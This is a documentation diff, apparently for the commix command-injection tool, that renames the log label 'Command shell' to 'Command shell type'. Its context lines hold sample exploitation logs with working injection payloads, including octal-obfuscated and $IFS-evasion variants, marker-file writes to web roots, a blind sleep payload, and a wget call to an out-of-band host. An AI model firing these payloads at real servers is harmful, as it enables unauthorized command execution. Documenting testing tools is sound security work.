@@ -53,7 +53,7 @@ similar asks the target for it by name):
 ```text
 [14:59:15] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 ```
 
 Nothing is enumerated on its own: `--current-user`, `--hostname`, `--sys-info` and the rest run
@@ -127,7 +127,7 @@ Parameter: ip (POST)
  * Payload: LFH;echo BCYBIS >/var/www/html/BCYBIS.txt;
 [23:12:18] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.25'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [23:12:18] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 [23:12:18] [info] Cleaning up the file ('BCYBIS.txt') used for command execution.
@@ -165,7 +165,7 @@ Parameter: ip (POST)
  * Payload: JBT\necho CLXSYI >/var/www/html/CLXSYI.txt\n
 [23:13:09] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.25'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [23:13:09] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 [23:13:09] [info] Cleaning up the file ('CLXSYI.txt') used for command execution.
@@ -198,7 +198,7 @@ Parameter: ip (POST)
  * Payload: ABB\necho CNDBTF >/var/www/html/CNDBTF.txt\n
 [23:13:57] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.25'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [23:13:57] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 [23:13:57] [info] Cleaning up the file ('CNDBTF.txt') used for command execution.
@@ -332,7 +332,7 @@ Parameter: addr (GET)
  * Payload: 127.0.0.1&&echo PBLMZA >/var/www/commix-testbed.com/public_html/PBLMZA.txt&&:
 [23:04:58] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [23:04:58] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
@@ -373,7 +373,7 @@ Parameter: user-agent (HTTP Header)
  * Payload: commix/v4.2.dev179 (https://commixproject.com)';echo TZRSNQ >/var/www/commix-testbed.com/public_html/TZRSNQ.txt;'
 [23:05:50] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [23:05:50] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
@@ -414,7 +414,7 @@ Parameter: referer (HTTP Header)
  * Payload: http://localhost:8081/scenarios/referer/referer(classic).php';echo IRMRRS >/var/www/commix-testbed.com/public_html/IRMRRS.txt;'
 [23:06:29] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [23:06:29] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
@@ -466,7 +466,7 @@ Parameter: addr (POST)
  * Payload: ;echo IENAIP >/var/www/commix-testbed.com/public_html/IENAIP.txt;
 [23:07:14] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [23:07:14] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
@@ -531,7 +531,7 @@ Parameter: addr (POST)
  * Payload: PVZ;echo HOKDZW >/var/www/commix-testbed.com/public_html/HOKDZW.txt;
 [23:07:57] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [23:07:57] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
@@ -597,7 +597,7 @@ Parameter: output (POST)
  * Payload: echo ;echo$IFS$9OVJYGY$(echo$IFS$9OVJYGY)OVJYGY;
 [19:44:59] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [19:44:59] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
@@ -649,7 +649,7 @@ Parameter: cmd (GET)
  * Payload: $'\151\144';$'\145\143\150\157' $'\113\104\101\122\101\132' >$'\057\166\141\162\057\167\167\167\057\150\164\155\154\057\113\104\101\122\101\132\056\164\170\164';
 [19:32:15] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [19:32:15] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
@@ -710,7 +710,7 @@ Parameter: page (GET)
  * Payload: |\necho HKIRRM >/var/www/html/HKIRRM.txt\n\nx
 [19:42:50] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, RB'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [19:42:50] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
@@ -773,7 +773,7 @@ Parameter: input (POST)
  * Payload: HOT＇&&echo BALCPK >/var/www/html/BALCPK.txt&&:＇
 [19:39:13] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PY'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [19:39:13] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
@@ -810,7 +810,7 @@ Parameter: addr (POST)
  * Payload: IUO;wget -qO- https://vb6iktbm81odwp375p582gwedfqhtegrs.oast.fun/VNHJEJ$((1704+7184))VNHJEJ;
 [23:08:58] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [23:08:59] [info] Re-run with the '--os-shell' switch to access a command shell.
 ```
 
@@ -855,7 +855,7 @@ Parameter: ip (POST)
  * Type: Blind command injection
  * Payload: 127.0.0.1\nsleep 5
 [09:58:55] [info] Fetching the target environment.
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 ```
 
 > [!NOTE]
@@ -915,7 +915,7 @@ Parameter: code (GET)
  * Payload: ___.`\145\143\150\157 \123\107\121\113\116\101 >/\166\141\162/\167\167\167/\150\164\155\154/\123\107\121\113\116\101.\164\170\164`
 [19:50:04] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [19:50:04] [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
